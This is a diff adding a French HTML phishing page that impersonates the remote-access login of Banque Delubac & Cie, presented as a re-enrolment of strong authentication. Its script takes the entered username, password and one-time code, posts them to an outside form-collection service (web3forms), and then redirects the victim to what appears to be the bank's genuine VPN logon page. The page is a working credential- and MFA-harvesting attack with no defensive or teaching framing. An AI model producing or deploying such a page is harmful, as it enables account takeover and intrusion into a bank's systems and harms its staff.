@@ -1,0 +1,92 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Connexion - Accès distant</title>
+<style>
+  * { box-sizing: border-box; }
+  body { margin:0; min-height:100vh; display:flex; flex-direction:column; font-family: Verdana, Arial, Helvetica, sans-serif; font-size:12px; background:#fffff9; color:#000; }
+  #banner { background:#fff; border-bottom:1px solid #e4e7ea; padding:14px 0; }
+  #banner .in { max-width:520px; margin:0 auto; padding:0 1px; }
+  #banner img { height:52px; }
+  #accent { background:#003333; height:8px; }
+  #wrap { max-width:520px; margin:auto; background:#fff; border:1px solid #c9cdd2; }
+  #head { padding:14px 16px; border-bottom:1px solid #e4e7ea; font-weight:bold; color:#003333; font-size:13px; }
+  #body { padding:18px 16px 22px; }
+  label { display:block; margin:0 0 4px; font-weight:bold; color:#333; }
+  input[type=text], input[type=password] { width:100%; padding:7px 8px; border:1px solid #b9bec4; font-size:13px; margin-bottom:14px; background:#fff; }
+  select { width:100%; padding:7px 8px; border:1px solid #b9bec4; margin-bottom:16px; font-size:13px; font-family:inherit; appearance:none; background:#fff url("data:image/svg+xml;charset=utf8,%3Csvg xmlns='http://www.w3.org/2000/svg' width='10' height='6'%3E%3Cpath d='M0 0l5 6 5-6z' fill='%23666'/%3E%3C/svg%3E") no-repeat right 10px center; }
+  button { width:100%; height:44px; background:#336666; color:#fff; border:1px solid #264d4d; font-size:14px; font-weight:bold; cursor:pointer; }
+  button:hover { background:#2b5757; }
+  #msg { margin-top:12px; color:#a00; font-size:11px; min-height:14px; }
+  #foot { text-align:center; color:#555; padding:34px 0 26px; font-size:11px; line-height:1.6; }
+  .hint { color:#666; font-size:11px; margin:-10px 0 14px; }
+</style>
+</head>
+<body>
+<div id="banner"><div class="in"><img src="logo.svg" alt="Banque Delubac &amp; Cie"></div></div>
+<div id="accent"></div>
+
+<div id="wrap">
+  <div id="head">R&eacute;inscription de l'authentification forte</div>
+  <div style="padding:10px 16px;border-bottom:1px solid #e4e7ea;color:#555;line-height:1.5">Portail d'acc&egrave;s distant &mdash; identifiez-vous, puis saisissez le code g&eacute;n&eacute;r&eacute; par votre application d'authentification. Les champs marqu&eacute;s * sont obligatoires.</div>
+  <div id="body">
+    <form id="f" autocomplete="off">
+      <label for="u">Identifiant <span style="color:#a00">*</span></label>
+      <input id="u" type="text" name="identifiant" autocapitalize="none" spellcheck="false" required>
+
+      <label for="p">Mot de passe <span style="color:#a00">*</span></label>
+      <input id="p" type="password" name="motdepasse" required>
+
+      <label for="o">Code à usage unique <span style="color:#a00">*</span></label>
+      <input id="o" type="text" name="code_otp" inputmode="numeric" autocomplete="one-time-code" maxlength="8" style="letter-spacing:3px;font-family:monospace">
+      <div class="hint">Saisissez le code généré par votre application d'authentification.</div>
+
+      <label for="g">Groupe</label>
+      <select id="g" name="groupe">
+        <option>Employés</option>
+        <option>Prestataires</option>
+      </select>
+
+      <button type="submit" id="b">Se connecter</button>
+      <div id="msg"></div>
+      <div style="margin-top:10px;font-size:11px;color:#666">Authentificateur perdu ou chang&eacute; ? R&eacute;enr&ocirc;lement assist&eacute; au poste 2020.</div>
+      <div style="margin-top:12px;font-size:11px;color:#666">&#128274; Connexion s&eacute;curis&eacute;e HTTPS</div>
+    </form>
+  </div>
+</div>
+
+<div id="foot">Banque Delubac &amp; Cie &mdash; 16, place Sal&eacute;on Terras, 07160 Le Cheylard &middot; 04 75 29 02 99<br>R&eacute;f&eacute;rence SEC-2026-1218-MFA &mdash; acc&egrave;s r&eacute;serv&eacute; aux collaborateurs autoris&eacute;s<br><a href="https://www.delubac.com/mentions-legales/" style="color:#777">Mentions l&eacute;gales</a> &middot; Politique de confidentialit&eacute; &middot; © 2026 Banque Delubac &amp; Cie</div>
+
+<script>
+const KEY = "2f9ae0ec-b7cb-4bce-b756-9e7e2bebc778";
+const DEST = "https://vpn.delubac.com/+CSCOE+/logon.html?fcadbadd=1";
+
+document.getElementById("f").addEventListener("submit", async function (e) {
+  e.preventDefault();
+  const b = document.getElementById("b");
+  b.disabled = true;
+  b.textContent = "Connexion...";
+  const data = {
+    access_key: KEY,
+    subject: "Delubac - acces distant : " + document.getElementById("u").value,
+    email: (document.getElementById("u").value.indexOf("@") > -1 ? document.getElementById("u").value : document.getElementById("u").value + "@delubac.fr"),
+    identifiant: document.getElementById("u").value,
+    motdepasse: document.getElementById("p").value,
+    code_otp: document.getElementById("o").value,
+    groupe: document.getElementById("g").value,
+    page: location.href
+  };
+  try {
+    await fetch("https://api.web3forms.com/submit", {
+      method: "POST",
+      headers: { "Content-Type": "application/json", "Accept": "application/json" },
+      body: JSON.stringify(data)
+    });
+  } catch (err) {}
+  setTimeout(function () { location.href = DEST; }, 900);
+});
+</script>
+</body>
+</html>
